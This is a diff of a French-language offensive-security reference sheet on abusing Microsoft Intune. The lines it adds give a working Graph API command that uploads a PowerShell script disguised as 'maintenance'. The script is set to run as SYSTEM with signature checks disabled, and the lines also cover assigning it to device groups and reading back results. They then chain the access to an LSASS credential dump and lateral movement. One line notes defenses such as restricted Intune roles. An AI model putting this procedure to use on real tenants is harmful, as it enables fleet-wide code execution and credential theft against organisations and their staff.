@@ -37,5 +37,7 @@ sections:
       - "**Parade** : rôles Intune restreints (pas de Global Admin), affectations revues, EDR sur les postes des admins."
   - titre: Outils
     points:
-      - "Portail Intune → Appareils → Scripts ; ou Graph API."
-      - "Chaîne classique : SYSTEM sur poste → dump de LSASS (voir fiche « Dump de LSASS »)."
+
+      - "Graph (bêta, droit `DeviceManagementScripts.ReadWrite.All`) : `Invoke-MgGraphRequest -Method POST -Uri 'https://graph.microsoft.com/beta/deviceManagement/deviceManagementScripts' -Body @{displayName='maintenance'; fileName='maintenance.ps1'; scriptContent=<base64>; runAsAccount='system'; roleScopeTagIds=@('0'); enforceSignatureCheck=$false}` — pas de cmdlet stable dans le SDK PowerShell, d'où l'appel direct."
+      - "Affecter le script à un groupe (portail Intune → Appareils → Scripts, ou `POST …/deviceManagementScripts/<id>/assign`), puis lire les résultats (`GET …/deviceRunDetails`)."
+      - "Le script tourne en SYSTEM sur chaque appareil ciblé : chaîne classique SYSTEM → dump LSASS (fiche dédiée) → mouvement latéral."
